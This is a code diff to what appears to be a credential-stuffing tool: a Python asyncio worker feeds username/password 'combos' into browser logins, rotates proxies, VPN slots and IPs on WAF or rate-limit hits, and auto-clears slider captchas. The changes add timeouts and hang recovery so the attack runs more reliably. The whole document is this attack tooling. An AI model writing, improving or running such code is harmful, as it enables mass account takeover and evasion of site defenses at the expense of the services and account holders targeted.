@@ -8334,8 +8334,8 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 return False
             seen_ep = vpn_coord.epoch if vpn_coord else 0
             try:
-                if await open_context_and_page(rotate_ip=(rotate_ip or t > 0), rotate_reason=(rotate_reason or ('bad' if t > 0 else ''))):
-                    if await ensure_slider_cleared():
+                if await asyncio.wait_for(open_context_and_page(rotate_ip=(rotate_ip or t > 0), rotate_reason=(rotate_reason or ('bad' if t > 0 else ''))), timeout=90.0):
+                    if await asyncio.wait_for(ensure_slider_cleared(), timeout=50.0):
                         return True
                     if vpn_coord and t >= (tries - 1):
                         stats['waf'] += 1
@@ -8366,8 +8366,14 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
         nonlocal ctx_gen, ctx_accts, ctx_waf_hits, ctx_ok_streak, slider_cleared, recovering
         t_rec = time.monotonic()
         async with ctx_cond:
+            _w_start = time.monotonic()
             while recovering:
-                await ctx_cond.wait()
+                try:
+                    await asyncio.wait_for(ctx_cond.wait(), timeout=35.0)
+                except asyncio.TimeoutError:
+                    if (time.monotonic() - _w_start) >= 120.0:
+                        recovering = False
+                        break
             # Another tab already rotated/refreshed this context; skip duplicate work
             if local_gen != ctx_gen:
                 _PERF.record_stall('lock', time.monotonic() - t_rec)
@@ -8394,7 +8400,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             p_tgt._obv_warmed = False
                         await p_tgt.goto(LOGIN_PAGE, wait_until="domcontentloaded", timeout=(25000 if _METER_PROXY is not None else 12000))
                         slider_cleared = False
-                        if await ensure_slider_cleared(target_page=p_tgt):
+                        if await asyncio.wait_for(ensure_slider_cleared(target_page=p_tgt), timeout=50.0):
                             return True
                     except Exception:
                         pass
@@ -8489,8 +8495,14 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                     can_create_tab = False
                     my_gen = ctx_gen
                     async with ctx_cond:
+                        _w2_start = time.monotonic()
                         while recovering:
-                            await ctx_cond.wait()
+                            try:
+                                await asyncio.wait_for(ctx_cond.wait(), timeout=35.0)
+                            except asyncio.TimeoutError:
+                                if (time.monotonic() - _w2_start) >= 120.0:
+                                    recovering = False
+                                    break
                         if pages[0] is None or ctx is None or (vpn_coord is not None and ctx_vpn_epoch != vpn_coord.epoch):
                             need_recover_gen = ctx_gen
                         else:
@@ -8588,10 +8600,15 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                         else:
                             _mlk = _get_browser_mouse_lock(cur_browser) if _use_lk_t else None
                             _wflk = (_mlk if _use_lk_t else contextlib.nullcontext()) if _use_cdp_def else (_get_win_fill_lock() if _PLAT.get('is_win') else _mlk)
-                        kind, res_data = await do_login_via_browser(
-                            p_tab, ctx, u, pw, wid, waf_lock=(waf_lock if _use_lk_t else None),
-                            drag_lock=_mlk, bring_front=_use_bf_t, fill_lock=_wflk,
+                        kind, res_data = await asyncio.wait_for(
+                            do_login_via_browser(
+                                p_tab, ctx, u, pw, wid, waf_lock=(waf_lock if _use_lk_t else None),
+                                drag_lock=_mlk, bring_front=_use_bf_t, fill_lock=_wflk,
+                            ),
+                            timeout=75.0,
                         )
+                    except asyncio.TimeoutError:
+                        kind, res_data = 'ERR', {'message': 'login_hang_timeout'}
                     except Exception as ex:
                         kind, res_data = 'ERR', {'message': str(ex)[:60]}
                     finally:
@@ -8886,10 +8903,11 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             raise RuntimeError(f"w{wid}_waf_rec:{_last_ctx_err}")
                         break
                     elif _should_req:
+                        _is_hang_tmo = (err_msg == 'login_hang_timeout')
                         if vpn_coord and (kind == 'RATE' or err_msg == 'timeout_waiting_response'):
                             await vpn_coord.on_waf_or_rate(seen_vpn_ep, kind or err_msg, browser_state, stats)
                         _is_px_req = (_ret_pfx == '__px:' or bool(res_data.get('proxy_407')))
-                        if cur_proxy_info and not res_data.get('proxy_407'):
+                        if cur_proxy_info and not res_data.get('proxy_407') and not _is_hang_tmo:
                             pk = _proxy_key(cur_proxy_info)
                             _is_px_force = err_msg in ('PROXY_HTTP_ERR', '407_TRAFFIC_EXHAUSTED')
                             _bump = 3 if _is_px_force else (2 if _ret_pfx == '__px:' else 1)
@@ -8900,12 +8918,13 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                         requeued = True
                         combo_q.task_done()
                         done_item = True
-                        _req_mode = 'rotate' if (_is_px_req or kind == 'RATE' or _acct_retries[retry_key] >= 2) else 'waf_refresh'
-                        if not await _recover_ctx(my_gen, _req_mode, target_tab=tab_idx, rotate_reason=('waf' if kind == 'RATE' else 'bad')):
+                        _req_mode = 'rotate' if (_is_hang_tmo or _is_px_req or kind == 'RATE' or _acct_retries[retry_key] >= 2) else 'waf_refresh'
+                        if not await _recover_ctx(my_gen, _req_mode, target_tab=tab_idx, rotate_reason=('' if _is_hang_tmo else ('waf' if kind == 'RATE' else 'bad'))):
                             raise RuntimeError(f"w{wid}_rate_rec:{_last_ctx_err}")
                         break
                     else:
-                        _is_net_err = any(k in err_low for k in ('timeout', 'timed_out', 'not_loaded', 'err_', 'reset', 'refused', 'aborted', 'socks', 'connection'))
+                        _is_hang_tmo = (err_msg == 'login_hang_timeout')
+                        _is_net_err = (not _is_hang_tmo) and any(k in err_low for k in ('timeout', 'timed_out', 'not_loaded', 'err_', 'reset', 'refused', 'aborted', 'socks', 'connection'))
                         if cur_proxy_info and _is_net_err:
                             pk = _proxy_key(cur_proxy_info)
                             _is_dom_miss = ('not_loaded' in err_low)
@@ -8915,7 +8934,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                                 _maybe_rotate_vpnpool_slot(cur_proxy_info, reason='bad')
                         if vpn_coord and _is_net_err:
                             await vpn_coord.on_waf_or_rate(seen_vpn_ep, err_msg[:20] or 'net_err', browser_state, stats)
-                        err_mode = 'rotate' if _acct_retries[retry_key] >= 2 else 'waf_refresh'
+                        err_mode = 'rotate' if (_is_hang_tmo or _acct_retries[retry_key] >= 2) else 'waf_refresh'
                         if not await _recover_ctx(my_gen, err_mode, target_tab=tab_idx, rotate_reason=('bad' if _is_net_err else '')):
                             raise RuntimeError(f"w{wid}_err_rec:{_last_ctx_err}")
             except BaseException:
